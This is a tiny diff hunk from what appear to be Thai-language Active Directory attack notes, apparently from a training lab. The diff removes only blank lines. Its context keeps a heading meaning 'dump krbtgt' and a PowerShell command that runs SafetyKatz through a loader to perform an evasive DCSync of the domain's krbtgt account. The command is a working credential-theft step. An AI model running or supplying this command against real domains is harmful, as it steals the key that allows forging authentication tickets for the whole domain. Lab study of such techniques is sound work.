@@ -18,8 +18,6 @@
 
 ### [[Mimikatz]]
 
-
-
 **ดึง krbtgt**:
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /user:dcorp\krbtgt" "exit"
